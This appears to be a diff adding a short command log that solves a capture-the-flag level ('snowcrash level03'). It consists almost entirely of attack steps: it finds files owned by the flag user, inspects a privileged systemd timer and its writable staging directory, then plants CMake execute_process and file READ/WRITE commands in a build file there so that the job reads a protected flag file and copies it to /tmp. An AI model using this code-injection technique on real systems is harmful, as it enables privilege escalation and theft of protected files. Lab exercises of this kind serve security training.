@@ -1,0 +1,12 @@
+find / -user flag03 -type f 2>/dev/null
+ls -la /opt/snowcrash/level03/CMakeLists.txt
+cat /opt/snowcrash/level03/CMakeLists.txt
+find / -iname '*burbclave*' 2>/dev/null
+systemctl cat burbclave.service
+systemctl cat burbclave.timer
+ls -la /var/lib/burbclave/
+ls -la /var/lib/burbclave/staging/
+ls -ld /home/flag03
+printf '%s\n' 'execute_process(COMMAND /bin/ls -la /home/flag03 OUTPUT_FILE /tmp/level03_listing)' > /var/lib/burbclave/staging/build.cmake
+printf '%s\n' 'file(READ "/home/flag03/.flag" FLAG_CONTENT)' 'file(WRITE "/tmp/level03_flag_output" "${FLAG_CONTENT}")' > /var/lib/burbclave/staging/build.cmake
+cat /tmp/level03_flag_output
